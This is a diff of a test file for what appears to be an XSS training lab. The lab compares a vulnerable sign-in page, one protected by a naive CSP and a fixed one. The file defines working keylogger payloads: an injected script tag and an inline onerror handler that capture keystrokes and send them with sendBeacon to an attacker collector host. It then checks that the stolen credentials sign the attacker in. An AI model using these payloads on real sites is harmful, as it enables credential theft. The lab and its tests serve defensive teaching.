@@ -1,6 +1,6 @@
 import { beforeEach, test } from "node:test";
 import assert from "node:assert/strict";
-import { ORIGINS, clearCollector, collectorLog, cookiePair, demoFences, getPage, inAttacker, postForm, presenterApi, readTrace } from "./helpers.ts";
+import { ORIGINS, clearCollector, collectorLog, cookiePair, demoFences, getPage, postForm, presenterApi, readTrace } from "./helpers.ts";
 
 const variant = "xss-keylogger";
 const base = (mode: string) => `${ORIGINS.shop}/v/${variant}/${mode}`;
@@ -11,14 +11,17 @@ const EXPIRED = "Your session has expired. Please sign in again.";
 const NOTICE = "Please sign in.";
 const SCRIPT = `<script src=//${collector}/k.js></script>`;
 // On `document`: a key pressed in a field and the form's submit both bubble up to it.
-const INLINE = `<img src=x onerror="let b='';document.onkeydown=e=>{b=b.concat(e.key.length>1?' ':e.key)};document.onsubmit=()=>navigator.sendBeacon('//${collector}/k',b)">`;
+// The keys go in the path of one /oob/naive/ request (Tab and Enter as "/"), so they show on loot/oob.
+const INLINE = `<img src=x onerror="let b='';document.onkeydown=e=>{b=b.concat(e.key.length>1?'/':e.key)};document.onsubmit=()=>navigator.sendBeacon('//${collector}/oob/naive/'.concat(b))">`;
 const VULN_LINK = `login?msg=${NOTICE}${SCRIPT}`;
 const INLINE_LINK = `login?msg=${NOTICE}${INLINE}`;
 /** A victim-bot path is one word: its spaces are written %20 (the server decodes them as the browser's link would). */
 const asBotPath = (link: string) => link.replaceAll(" ", "%20");
 /** The lesson's victim-bot fences, in order: the script link (Vulnerable), the same on Naive, the inline link (Naive). */
 const BOT = { script: 0, scriptOnNaive: 1, inline: 2 } as const;
-const KEYS = /POST \/k \S+ erik\.lund lingonberry-2021$/m;
+/** k.js's callback: the keys in the path, on the mode's /oob/ page. */
+const KEYS = (mode: string) => new RegExp(`POST /oob/${mode}/erik\\.lund/lingonberry-2021/? from=`);
+const lootPage = (mode: string) => getPage(`${ORIGINS.collector}/loot/oob/${mode}`);
 
 beforeEach(clearCollector);
 
@@ -49,7 +52,9 @@ test("the lesson's links are the payloads the tests use", async () => {
   ]);
   // The attacker signs in as Erik in the Victim pane with what the keylogger recorded.
   assert.deepEqual(await demoFences("A03/xss/keylogger.md", "victim"), ["erik.lund", "lingonberry-2021"]); // secret-scan:allow
-  assert.deepEqual(await demoFences("A03/xss/keylogger.md"), Array(2).fill("grep 'POST /k' ~/collector.log | tail -1"));
+  // No terminal step: the keys land on the collector's Callbacks page in the Victim pane.
+  assert.deepEqual(await demoFences("A03/xss/keylogger.md"), []);
+  assert.deepEqual(await demoFences("A03/xss/keylogger.md", "attacker-web"), ["loot/oob", "loot/oob"]);
   for (const link of [VULN_LINK, INLINE_LINK]) assert.doesNotMatch(link.split("?msg=")[1]!, /[+&#]/, "the query parser keeps the payload whole");
 });
 
@@ -65,13 +70,10 @@ test("vulnerable: the notice comes back raw", async () => {
 
 test("vulnerable: Erik's keystrokes reach the collector, and they sign the attacker in", { timeout: 90_000 }, async () => {
   await erikFollows("vulnerable", BOT.script);
-  await waitFor(KEYS);
+  await waitFor(KEYS("vulnerable"));
   assert.match(await collectorLog(), /GET \/k\.js/);
-  assert.match(await collectorLog(), /POST \/k \/v\/xss-keylogger\/vulnerable\/login erik\.lund lingonberry-2021$/m);
-  const [grep] = await demoFences("A03/xss/keylogger.md");
-  const out = await inAttacker([grep!]);
-  assert.equal(out.code, 0, out.stderr);
-  assert.match(out.stdout, /POST \/k \/v\/xss-keylogger\/vulnerable\/login erik\.lund lingonberry-2021$/m);
+  const loot = await lootPage("vulnerable");
+  assert.match(loot.text, /<td>\/oob\/vulnerable\/erik\.lund\/lingonberry-2021<\/td>/);
   // The lesson's two victim fences: the captured username and password, typed into the plain sign-in page.
   const [customer, secret] = await demoFences("A03/xss/keylogger.md", "victim");
   assert.match((await getPage(`${base("vulnerable")}/login`)).text, /name="customer"[\s\S]*name="secret"/);
@@ -89,7 +91,7 @@ test("naive: the CSP blocks the external keylogger", { timeout: 60_000 }, async 
   assert.ok((await res.text()).includes(`${NOTICE}${SCRIPT}</p>`), "the notice is still raw: only the CSP stops the script");
   await erikFollows("naive", BOT.scriptOnNaive);
   await new Promise((r) => setTimeout(r, 3000));
-  assert.doesNotMatch(await collectorLog(), /k\.js|\/k/, "the script never loaded, so nothing was sent");
+  assert.doesNotMatch(await collectorLog(), /k\.js|\/oob\/naive\//, "the script never loaded, so nothing was sent");
   const blocked = await readTrace(variant, (e) => e["kind"] === "note" && e["mode"] === "naive" && /^blocked by CSP: .*the script 'http:\/\/127\.0\.0\.1:\d+\/k\.js' violates .*script-src 'self' 'unsafe-inline'/.test(String(e["detail"])));
   assert.equal(blocked["service"], "victim");
 });
@@ -98,10 +100,9 @@ test("naive: an inline keylogger runs under 'unsafe-inline'", { timeout: 60_000 
   const r = await getPage(`${base("naive")}/${INLINE_LINK}`);
   assert.ok(r.text.includes(`${NOTICE}${INLINE}</p>`), "the handler comes back raw");
   await erikFollows("naive", BOT.inline);
-  await waitFor(/POST \/k erik\.lund lingonberry-2021$/m);
+  await waitFor(KEYS("naive"));
   assert.doesNotMatch(await collectorLog(), /k\.js/);
-  const [, grep] = await demoFences("A03/xss/keylogger.md");
-  assert.match((await inAttacker([grep!])).stdout, /POST \/k erik\.lund lingonberry-2021$/m);
+  assert.match((await lootPage("naive")).text, /<td>\/oob\/naive\/erik\.lund\/lingonberry-2021\/?<\/td>/);
 });
 
 test("fixed: free text is never shown, msg=expired is, and nothing reaches the collector", { timeout: 90_000 }, async () => {
@@ -119,5 +120,5 @@ test("fixed: free text is never shown, msg=expired is, and nothing reaches the c
   await erikFollows("fixed", BOT.script);
   await erikFollows("fixed", BOT.inline);
   await new Promise((r) => setTimeout(r, 3000));
-  assert.doesNotMatch(await collectorLog(), /\/k/);
+  assert.doesNotMatch(await collectorLog(), /k\.js|\/oob\/fixed\//);
 });
